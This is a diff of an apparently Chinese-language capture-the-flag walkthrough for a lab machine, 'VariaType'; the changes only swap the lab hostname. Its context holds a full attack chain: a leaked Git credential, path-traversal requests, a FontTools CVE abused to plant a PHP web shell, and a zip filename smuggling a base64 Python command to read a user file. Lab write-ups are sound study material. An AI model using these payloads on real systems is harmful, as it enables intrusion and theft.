@@ -13,7 +13,7 @@ $ nmap -sC -sV -p- <TARGET_IP>
 HTTP 重定向和页面内容会提供虚拟主机线索。确认主站和 Portal 后，将两个主机名加入 hosts：
 
 ~~~text
-<TARGET_IP> variatype.test portal.variatype.test
+<TARGET_IP> variatype.ttp portal.variatype.ttp
 ~~~
 
 ## Git 历史中的门户凭据
@@ -21,7 +21,7 @@ HTTP 重定向和页面内容会提供虚拟主机线索。确认主站和 Porta
 Portal 的 Git 元数据可匿名访问。克隆仓库并检查认证文件历史：
 
 ~~~bash
-$ git clone http://portal.variatype.test/.git portal-source
+$ git clone http://portal.variatype.ttp/.git portal-source
 $ git -C portal-source log --all -p -- auth.php
 +    'gitbot' => 'MossyHarborSilverJuniperOrbitQuartz'
 ~~~
@@ -35,11 +35,11 @@ $ git -C portal-source log --all -p -- auth.php
 ~~~bash
 $ curl -sS -b cookies.txt --get \
   --data-urlencode 'f=....//....//....//....//....//etc/nginx/sites-available/default' \
-  http://portal.variatype.test/download.php
+  http://portal.variatype.ttp/download.php
 
 $ curl -sS -b cookies.txt --get \
   --data-urlencode 'f=....//....//....//....//....//opt/variatype/app.py' \
-  http://portal.variatype.test/download.php
+  http://portal.variatype.ttp/download.php
 ~~~
 
 Flask 调用 FontTools 4.50.0 的 `varLib` CLI 处理 DesignSpace。CVE-2025-66034 允许不受约束的输出文件名越过临时目录；DesignSpace 的 `labelname` 内容又会进入生成字体数据。本 Lab 中 Flask 用户属于 `www-data` 组，Portal 文档根目录对该组可写。
@@ -48,7 +48,7 @@ Flask 调用 FontTools 4.50.0 的 `varLib` CLI 处理 DesignSpace。CVE-2025-660
 
 ~~~xml
 <variable-font name="VariaType"
-               filename="/var/www/portal.variatype.test/public/variatype-shell.php">
+               filename="/var/www/portal.variatype.ttp/public/variatype-shell.php">
   <axis-subsets><axis-subset name="Weight"/></axis-subsets>
 </variable-font>
 <labelname xml:lang="en"><![CDATA[
@@ -58,7 +58,7 @@ VariaType output: <?php echo shell_exec($_REQUEST["cmd"]);?>]]]]><![CDATA[>]]></
 通过主站正常生成表单提交文件。生成后确认 PHP 执行身份：
 
 ~~~bash
-$ curl -sS -d 'cmd=id' http://portal.variatype.test/variatype-shell.php
+$ curl -sS -d 'cmd=id' http://portal.variatype.ttp/variatype-shell.php
 VariaType output: uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ~~~
 
@@ -84,7 +84,7 @@ import zipfile
 payload = (
     "import shutil;"
     "shutil.copyfile('/home/steve/user.txt',"
-    "'/var/www/portal.variatype.test/public/files/user_proof.txt')"
+    "'/var/www/portal.variatype.ttp/public/files/user_proof.txt')"
 )
 encoded = base64.urlsafe_b64encode(payload.encode()).decode()
 member = f"""$(python3 -c "import base64;exec(base64.urlsafe_b64decode('{encoded}'))").ttf"""
@@ -98,7 +98,7 @@ with zipfile.ZipFile("validation-job.zip", "w", compression=zipfile.ZIP_DEFLATED
 ~~~bash
 $ base64 -w0 validation-job.zip > archive.b64
 $ ARCHIVE=$(cat archive.b64)
-$ curl -sS -b cookies.txt --data-urlencode "cmd=printf '%s' '$ARCHIVE' | base64 -d > /var/www/portal.variatype.test/public/files/validation-job.zip" http://portal.variatype.test/variatype-shell.php
+$ curl -sS -b cookies.txt --data-urlencode "cmd=printf '%s' '$ARCHIVE' | base64 -d > /var/www/portal.variatype.ttp/public/files/validation-job.zip" http://portal.variatype.ttp/variatype-shell.php
 ~~~
 
 等待 Cron 处理，再从 Portal 下载 `user_proof.txt`。该文件内容就是 Steve 阶段的 User Flag。
